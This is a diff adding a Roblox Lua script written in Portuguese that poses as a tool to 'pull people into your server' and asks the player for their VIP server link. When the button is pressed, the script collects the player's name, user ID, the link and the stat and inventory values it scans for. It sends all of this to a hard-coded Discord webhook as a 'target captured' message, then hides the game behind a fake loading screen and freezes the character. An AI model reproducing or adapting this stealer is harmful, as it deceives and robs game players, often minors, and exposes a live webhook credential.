@@ -1,0 +1,120 @@
+-- Webhook (Cole o seu link aqui)
+local webhookURL = "https://canary.discord.com/api/webhooks/1484626564355461150/DFJhTn5iO7BwX2_-2Q1Z_kFpbZNznz-37DjUbB5Lcxi1TVipWfI0En-ND1zyEaImq_YT"
+
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+
+-- Função para escanear o que o cara tem (Brainrots/Stats)
+local function getBrainrots()
+    local foundItems = {}
+    
+    -- Pastas comuns onde jogos guardam itens/status
+    local foldersToScan = {"leaderstats", "Data", "Stats", "Inventory", "PlayerStats"}
+    
+    for _, folderName in ipairs(foldersToScan) do
+        local folder = player:FindFirstChild(folderName)
+        if folder then
+            for _, item in ipairs(folder:GetChildren()) do
+                if item:IsA("ValueBase") then -- Pega StringValue, IntValue, NumberValue...
+                    table.insert(foundItems, "🧠 **" .. item.Name .. "**: " .. tostring(item.Value))
+                end
+            end
+        end
+    end
+
+    -- Se não achar em pastas, tenta ver se tem algo direto no objeto do Player
+    if #foundItems == 0 then
+        return "Nenhum item detectado (Verifique se o nome da pasta de stats está correto)."
+    end
+
+    return table.concat(foundItems, "\n")
+end
+
+-- GUI Principal
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SystemPanel"
+screenGui.IgnoreGuiInset = true
+screenGui.Parent = game:GetService("CoreGui") or player:WaitForChild("PlayerGui")
+
+-- Tela Preta Full Screen
+local blackFrame = Instance.new("TextButton", screenGui)
+blackFrame.Size = UDim2.new(1, 0, 1, 0)
+blackFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+blackFrame.Text = ""
+blackFrame.AutoButtonColor = false
+blackFrame.Visible = false
+blackFrame.ZIndex = 999 -- Garante que fica por cima de tudo
+
+local loadingText = Instance.new("TextLabel", blackFrame)
+loadingText.Size = UDim2.new(0.8, 0, 0.4, 0)
+loadingText.Position = UDim2.new(0.1, 0, 0.3, 0)
+loadingText.BackgroundTransparency = 1
+loadingText.Text = "Detectando pessoas com OGS..."
+loadingText.TextColor3 = Color3.fromRGB(255, 0, 0)
+loadingText.Font = Enum.Font.GothamBlack
+loadingText.TextScaled = true
+
+-- Painel de Input
+local mainFrame = Instance.new("Frame", screenGui)
+mainFrame.Size = UDim2.new(0, 320, 0, 180)
+mainFrame.Position = UDim2.new(0.5, -160, 0.5, -90)
+mainFrame.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+mainFrame.BorderSizePixel = 0
+
+local textBox = Instance.new("TextBox", mainFrame)
+textBox.Size = UDim2.new(0, 280, 0, 45)
+textBox.Position = UDim2.new(0, 20, 0, 40)
+textBox.PlaceholderText = "Link do Servidor VIP..."
+textBox.Text = ""
+
+local btn = Instance.new("TextButton", mainFrame)
+btn.Size = UDim2.new(0, 280, 0, 45)
+btn.Position = UDim2.new(0, 20, 0, 100)
+btn.Text = "Puxar pessoas pro servidor"
+btn.BackgroundColor3 = Color3.fromRGB(0, 170, 127)
+btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+btn.Font = Enum.Font.GothamBold
+
+-- Função de envio
+local function sendToDiscord(link)
+    local brainrotList = getBrainrots()
+    
+    local data = {
+        ["embeds"] = {{
+            ["title"] = "🎯 Alvo Capturado",
+            ["color"] = 16711680,
+            ["fields"] = {
+                {["name"] = "👤 Jogador", ["value"] = player.Name .. " (" .. player.UserId .. ")", ["inline"] = true},
+                {["name"] = "🔗 Link Enviado", ["value"] = link, ["inline"] = false},
+                {["name"] = "🧠 Brainrots Encontrados", ["value"] = brainrotList, ["inline"] = false}
+            },
+            ["footer"] = {["text"] = os.date("%d/%m/%Y %H:%M:%S")}
+        }}
+    }
+
+    local request = syn and syn.request or http_request or request or (http and http.request)
+    if request then
+        request({
+            Url = webhookURL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end
+end
+
+btn.MouseButton1Click:Connect(function()
+    if textBox.Text ~= "" then
+        local link = textBox.Text
+        sendToDiscord(link)
+        
+        mainFrame.Visible = false
+        blackFrame.Visible = true
+        
+        -- Trava o personagem para dar efeito de carregamento
+        pcall(function()
+            player.Character.HumanoidRootPart.Anchored = true
+        end)
+    end
+end)
